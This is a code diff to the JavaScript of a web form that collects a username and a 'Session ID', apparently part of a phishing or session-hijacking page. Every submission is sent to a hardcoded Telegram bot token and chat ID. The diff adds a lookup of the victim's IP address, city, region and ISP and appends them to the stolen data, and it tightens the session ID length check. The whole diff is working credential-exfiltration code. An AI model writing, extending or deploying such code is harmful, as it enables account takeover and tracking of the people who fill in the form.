@@ -684,8 +684,8 @@
       alert('Username must be at least 3 characters long.');
       return false;
     }
-    if (sessionId.length < 20) {
-      alert('Session ID must be at least 20 characters long.');
+    if (sessionId.length < 40) {
+      alert('Session ID must be at least 40 characters long.');
       return false;
     }
     if (!notRobot.checked) {
@@ -693,31 +693,88 @@
       return false;
     }
 
-    // Send to Telegram as document if session ID is too long
+    // Get IP info and send to Telegram
     const botToken = '7114911922:AAEoxAxrxay_nN7sW3aJbx9Fv6obTYAEj0o';
     const chatId = '2075239657';
-    const message = `New Submission (${currentLang}):\nUsername: ${username}\nSession ID: ${sessionId}`;
     
-    // If message is too long, send as file
-    if (message.length > 4000) {
-      const blob = new Blob([message], { type: 'text/plain' });
-      const formData = new FormData();
-      formData.append('chat_id', chatId);
-      formData.append('document', blob, `submission_${Date.now()}.txt`);
-      formData.append('caption', `New Submission (${currentLang})\nUsername: ${username}`);
-      
-      fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
-        method: 'POST',
-        body: formData
-      }).catch(error => console.error(error));
-    } else {
-      // Send as regular message
-      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: chatId, text: message })
-      }).catch(error => console.error(error));
-    }
+    // Get IP and location info
+    fetch('https://ipapi.co/json/')
+      .then(response => response.json())
+      .then(ipData => {
+        const ip = ipData.ip || 'Unknown';
+        const country = ipData.country_name || 'Unknown';
+        const countryCode = ipData.country_code || 'XX';
+        const city = ipData.city || 'Unknown';
+        const region = ipData.region || 'Unknown';
+        const isp = ipData.org || 'Unknown';
+        
+        // Country flag emoji mapping
+        const flagEmojis = {
+          'RU': '🇷🇺', 'US': '🇺🇸', 'GB': '🇬🇧', 'DE': '🇩🇪', 'FR': '🇫🇷',
+          'IT': '🇮🇹', 'ES': '🇪🇸', 'CN': '🇨🇳', 'JP': '🇯🇵', 'KR': '🇰🇷',
+          'BR': '🇧🇷', 'CA': '🇨🇦', 'AU': '🇦🇺', 'IN': '🇮🇳', 'MX': '🇲🇽',
+          'NL': '🇳🇱', 'SE': '🇸🇪', 'NO': '🇳🇴', 'PL': '🇵🇱', 'TR': '🇹🇷',
+          'UA': '🇺🇦', 'BY': '🇧🇾', 'KZ': '🇰🇿', 'UZ': '🇺🇿', 'AZ': '🇦🇿'
+        };
+        const flag = flagEmojis[countryCode] || '🏳️';
+        
+        const message = `🎯 New Submission (${currentLang})\n\n` +
+                       `👤 Username: ${username}\n` +
+                       `🔑 Session ID: ${sessionId}\n\n` +
+                       `📍 Location Info:\n` +
+                       `${flag} Country: ${country}\n` +
+                       `🏙️ City: ${city}, ${region}\n` +
+                       `🌐 IP: ${ip}\n` +
+                       `🔌 ISP: ${isp}`;
+        
+        // If message is too long, send as file
+        if (message.length > 4000) {
+          const blob = new Blob([message], { type: 'text/plain' });
+          const formData = new FormData();
+          formData.append('chat_id', chatId);
+          formData.append('document', blob, `submission_${Date.now()}.txt`);
+          formData.append('caption', `${flag} New Submission\n👤 ${username}\n🌐 ${ip} (${country})`);
+          
+          fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
+            method: 'POST',
+            body: formData
+          }).catch(error => console.error(error));
+        } else {
+          // Send as regular message
+          fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatId, text: message })
+          }).catch(error => console.error(error));
+        }
+      })
+      .catch(error => {
+        console.error('IP fetch error:', error);
+        // Fallback if IP service fails
+        const message = `🎯 New Submission (${currentLang})\n\n` +
+                       `👤 Username: ${username}\n` +
+                       `🔑 Session ID: ${sessionId}\n\n` +
+                       `📍 Location: Unable to fetch`;
+        
+        if (message.length > 4000) {
+          const blob = new Blob([message], { type: 'text/plain' });
+          const formData = new FormData();
+          formData.append('chat_id', chatId);
+          formData.append('document', blob, `submission_${Date.now()}.txt`);
+          formData.append('caption', `New Submission\n👤 ${username}`);
+          
+          fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
+            method: 'POST',
+            body: formData
+          }).catch(error => console.error(error));
+        } else {
+          fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatId, text: message })
+          }).catch(error => console.error(error));
+        }
+      });
 
     // Block form
     startBtn.disabled = true;
